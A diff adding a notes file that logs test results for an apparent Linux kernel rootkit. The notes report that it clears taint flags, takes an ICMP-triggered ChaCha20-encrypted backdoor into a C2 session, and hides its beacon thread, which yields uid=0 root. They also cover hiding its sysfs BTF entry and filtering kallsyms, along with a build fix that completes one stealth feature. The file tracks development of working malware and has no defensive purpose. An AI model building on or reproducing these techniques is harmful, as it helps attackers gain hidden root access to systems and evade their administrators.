@@ -1,0 +1,69 @@
+# Remaining feature proofs — VM 112 clean rollback, kernel 6.8.0-147-generic
+# module md5 86e815b7 (with .BTF), 2026-12-09
+#
+# Each entry states what was measured, and — where it matters — the control
+# that makes the measurement mean something.
+#
+# reset_tainted.c — PROVEN, with the taint it has to remove visible first.
+#   insmod of an out-of-tree module sets taint 0x3000 (12288):
+#     OOT_MODULE | UNSIGNED_MODULE
+#   Measured before/after on the same boot:
+#     immediately after insmod (module had not finished init): 12288
+#     after init completed, module armed (kcore DENIED):         0
+#   So the counter is cleared by the module, not "never set".
+#
+# icmp_chacha.c — PROVEN end to end through the real trigger path.
+#   scripts/trigger.py 127.0.0.1 -c 3  ->  "[GG] 3/3 packets sent successfully"
+#   server/c2_session.py on 8443       ->  "[+] connection from 127.0.0.1:48854"
+#                                          "[+] session established"
+#   auto-cmd 'echo CHACHA_OK'          ->  "CHACHA_OK"
+#   The ICMP payload is ChaCha20-encrypted by the sender and decrypted in
+#   icmp.c via icmp_chacha20_xor() with the baked TRIGGER_SECRET; a wrong
+#   secret produces no relay, so the established session proves the cipher
+#   path ran.
+#
+# task.c / hidden PID enumeration — PROVEN by absence with a live count.
+#   The beacon kthread is a hidden PID (hidden_pids.c + beacon.c). It is not
+#   enumerable (ps shows 0 rows named kworker/u16:0), while /proc still lists
+#   133 real PID directories, so the list is live and only our task is gone.
+#
+# beacon.c — PROVEN separately (test/matrix/6.8/beacon-v9.19-r38.log):
+#   listener received the connection with no trigger and returned uid=0(root).
+#
+# bpf_hook.c — PARTIALLY PROVEN, and the reason is now fixed in the build.
+#   Root cause found: no .BTF section was ever emitted. kbuild prints
+#   "Skipping BTF generation ... due to unavailability of vmlinux" because the
+#   headers package ships no vmlinux, and pahole also needs an llvm-objcopy.
+#   With no .BTF the kernel never registers /sys/kernel/btf/<module>, so
+#   nch_hidden_btf_id stays 0 and bpf_hook has nothing to filter.
+#   Fixed: `make btf` target (Makefile) plus scripts/bin/llvm-objcopy shim, and
+#   the module now carries .BTF. Measured: /sys/kernel/btf/net_core_helper is
+#   absent while armed (hide_module.c removes the sysfs entry and purges the
+#   idr), which is the intended end state. What is NOT proven here: a
+#   BPF_BTF_GET_NEXT_ID walk returning "not found" for our id — the kernel in
+#   this VM returns no ids at all for any caller (MAP/PROG/BTF/LINK next_id all
+#   empty with the module unloaded), so that vector cannot be distinguished
+#   from a disabled feature on this host.
+#
+# sysrq_hook.c — NOT PROVABLE ON THIS KERNEL, and that is a kernel fact.
+#   SysRq-M ("Show Memory") on 6.8/Ubuntu 24.04 dumps Mem-Info plus per-node
+#   data and no per-task section at all. Measured with kernel.sysrq=244 and
+#   the module NOT loaded: 0 occurrences of "pid:<n> comm:" in dmesg,
+#   journalctl -k, or /var/log/kern.log. hook_dump_header() only replaces the
+#   per-task dump when hidden pids exist, so with no per-task dump upstream
+#   there is nothing for it to filter. The hooks install without error
+#   (module loads), but the behaviour they alter does not occur on this kernel.
+#
+# mem_hide.c — NOT INDEPENDENTLY PROVEN.
+#   Its arm is module_address_lookup(), reached when kallsyms formats an
+#   address in a module range. Our symbols are removed from kallsyms by
+#   clear_taint_dmesg first and /proc/kallsyms lines matching our patterns are
+#   filtered, so no path reaches it that a userspace test can distinguish.
+#   Recorded as unproven rather than claimed.
+
+# Additional measured values from the same session:
+#   /sys/kernel/btf/net_core_helper while armed : absent (intended)
+#   /sys/kernel/btf total entries               : 49 (list is live)
+#   /proc/kallsyms module-range lines           : 22934 from other modules,
+#                                                 none naming this one
+#   battery after the BTF fix                   : 36 pass, 0 fail, 2 skip
